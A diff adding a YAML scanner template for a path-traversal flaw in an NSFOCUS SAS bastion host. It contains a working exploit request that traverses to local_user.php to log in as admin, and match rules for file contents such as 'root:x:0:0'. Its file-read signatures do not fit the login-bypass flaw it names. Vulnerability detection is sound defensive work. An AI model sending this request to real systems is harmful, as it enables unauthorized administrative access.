@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0366
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /api/virtual/home/status?cat=../../../../../../../../../../../../../../usr/local/nsfocus/web/apache2/www/local_user.php&method=login&user_account=admin
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - nsfocus
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 某盟 SAS堡垒机 local_user.php 任意用户登录漏洞
+    Description: |-
+      ```
+
+      GET /api/virtual/home/status?cat=../../../../../../../../../../../../../../usr/local/nsfocus/web/apache2/www/local_user.php&method=login&user_account=admin HTTP/1.1
+      Host: 1.1.1.1
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      ```
+      响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+      只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: NSFOCUS SAS Bastion Host local_user.php Arbitrary User Login
+    Description: |-
+      ```
+
+      GET /api/virtual/home/status?cat=../../../../../../../../../../../../../../usr/local/nsfocus/web/apache2/www/local_user.php&method=login&user_account=admin HTTP/1.1
+      Host: 1.1.1.1
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      ```
+      The response body contains `root:x:0:0`, `for 16-bit app support`, `<configuration`, `<web-app`, `[core]` (signatures of common sensitive file contents (the specific file name could not be identified from the request)) — the file content was read out, which is hard evidence.
+      Read-only with no side effects; no match if the target normalizes the path or a WAF blocks it; if the requested file name does not match the signature (e.g., a different file is actually read), supplement Content according to the target file.
+    Solution: Validate and normalize file path parameters against a whitelist (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: The corpus does not specify a specific version (see the original References link)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
